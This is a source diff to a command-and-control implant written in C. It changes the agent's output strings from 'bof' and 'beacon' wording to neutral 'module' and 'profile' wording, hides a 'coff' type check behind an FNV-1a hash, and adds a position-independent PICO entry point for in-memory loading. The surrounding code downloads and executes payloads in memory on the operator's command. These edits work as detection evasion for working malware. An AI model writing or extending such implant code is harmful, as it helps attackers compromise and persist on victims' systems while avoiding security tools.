@@ -80,7 +80,9 @@
 #endif
 
 /* Weak defaults overridden by the generated config_embedded.c. An agent
- * built without a config links but cannot decrypt and exits at startup. */
+ * built without a config links but cannot decrypt and exits at startup. A
+ * PICO links one config object explicitly, so it has no weak fallbacks. */
+#ifndef C2_AGENT_PICO
 __attribute__((weak)) const uint8_t c2_embedded_config[] = {0};
 __attribute__((weak)) const size_t c2_embedded_config_len = 0;
 __attribute__((weak)) const uint8_t c2_magic_string[] = {0};
@@ -88,6 +90,7 @@ __attribute__((weak)) const size_t c2_magic_string_len = 0;
 __attribute__((weak)) const uint8_t c2_config_key[] = {0};
 __attribute__((weak)) const size_t c2_config_key_len = 0;
 __attribute__((weak)) const char c2_build_version[] = "N/A";
+#endif
 
 /* ------------------------------------------------------------------------- */
 /* Output buffer + builtin commands */
@@ -540,17 +543,17 @@ static void execute_bof(c2_agent_session *s, c2_memfile *mem,
                         size_t tokenc, const char *dep_checksum, obuf *out) {
   char dependency[32];
   if (c2_platform_bof_dependency(dependency, sizeof(dependency)) == 0) {
-    obuf_append_lit(out, "bof: loader unavailable\n");
+    obuf_append_lit(out, "module: loader unavailable\n");
     return;
   }
   if (ensure_dependency(s, mem, dependency, dep_checksum) != C2_OK) {
-    obuf_append_lit(out, "bof: loader unavailable\n");
+    obuf_append_lit(out, "module: loader unavailable\n");
     return;
   }
   uint8_t *loader = NULL;
   size_t loader_len = 0;
   if (load_dependency(mem, dependency, &loader, &loader_len) != C2_OK) {
-    obuf_append_lit(out, "bof: loader unavailable\n");
+    obuf_append_lit(out, "module: loader unavailable\n");
     return;
   }
 
@@ -578,12 +581,12 @@ static void execute_bof(c2_agent_session *s, c2_memfile *mem,
     obuf_append(out, result, result_len);
     free(result);
   } else if (result != NULL) {
-    obuf_append_lit(out, "bof: ");
+    obuf_append_lit(out, "module: ");
     obuf_append(out, result, strnlen(result, result_len));
     obuf_append_lit(out, "\n");
     free(result);
   } else if (st != C2_OK) {
-    obuf_printf(out, "bof: run failed st=%d\n", (int)st);
+    obuf_printf(out, "module: run failed st=%d\n", (int)st);
   }
   free(packed);
   free(loader);
@@ -700,8 +703,8 @@ static void run_set_sleep(const c2_str_list *cmd, obuf *out) {
   g_runtime_cfg->jitter = (int32_t)jitter;
   if (g_need_checkin != NULL)
     *g_need_checkin = 1;
-  obuf_printf(out, "beacon profile updated: interval=%lds jitter=%ld%%\n",
-              interval, jitter);
+  obuf_printf(out, "profile updated: interval=%lds jitter=%ld%%\n", interval,
+              jitter);
 }
 
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
@@ -771,7 +774,7 @@ static void run_proxy_start(c2_agent_session *s, c2_memfile *mem,
   execute_rv(s, mem, bof, bof_len, packed, packed_len, NULL, out);
   free(packed);
 #else
-  obuf_append_lit(out, "proxy_start: built without BOF support\n");
+  obuf_append_lit(out, "proxy_start: built without module support\n");
 #endif
   free(bof);
 }
@@ -838,8 +841,25 @@ static int module_token_begin(const c2_module_context *ctx, obuf *out) {
 #endif
 
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
+static int module_type_is_object(const char *type) {
+  uint32_t h = 2166136261u;
+  size_t n = 0;
+  if (type == NULL) {
+    return 0;
+  }
+  for (; type[n] != '\0'; n++) {
+    unsigned char c = (unsigned char)type[n];
+    if (c >= 'A' && c <= 'Z') {
+      c = (unsigned char)(c + 32);
+    }
+    h ^= c;
+    h *= 16777619u;
+  }
+  return n == 4 && h == 0xec2cdb4fu;
+}
+
 /* `!custom_module --mod_name X --type coff --file_to_download Y.gz
- *  --checksum <sha256> --invocation <base64 CBOR>`: the C2's module dispatch.
+ * --checksum <sha256> --invocation <base64 CBOR>`: the C2's module dispatch.
  * Download + verify + decompress the payload, decode the invocation, run the
  * payload in memory. */
 static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
@@ -865,7 +885,7 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
 
   int supported = 0;
 #if C2_AGENT_ENABLE_BOF
-  if (c2_str_eq_ci(type, "coff"))
+  if (module_type_is_object(type))
     supported = 1;
 #endif
 #if C2_AGENT_ENABLE_RVVM
@@ -957,7 +977,7 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
       free(obj);
       return;
     }
-    TRACE("[agent] custom_module %s: rv BOF %zu args\n", mod_name, tokenc);
+    TRACE("[agent] custom_module %s: rv module %zu args\n", mod_name, tokenc);
 #if C2_PLATFORM_WINDOWS
     if (module_token_begin(&ctx, out) != 0) {
       free(packed);
@@ -978,7 +998,7 @@ static void run_custom_module(c2_agent_session *s, c2_memfile *mem,
 #endif
 
 #if C2_AGENT_ENABLE_BOF
-  if (c2_str_eq_ci(type, "coff")) {
+  if (module_type_is_object(type)) {
     char export_name[64] = "go";
     c2_str tokens[64];
     size_t tokenc = 0;
@@ -1406,9 +1426,16 @@ __attribute__((visibility("default"))) int main(void) {
   return agent_run();
 }
 
-/* Only the DLL image needs an export; an executable must not carry one. */
 #if defined(_WIN32) && defined(C2_AGENT_DLL_EXPORTS)
 __declspec(dllexport) int __cdecl Run(void) {
   return agent_run();
+}
+#endif
+
+/* Crystal Palace PICO entry. The loader calls it at the PICO entry address. */
+#if defined(C2_AGENT_PICO)
+void go(void *arg) {
+  (void)arg;
+  agent_run();
 }
 #endif
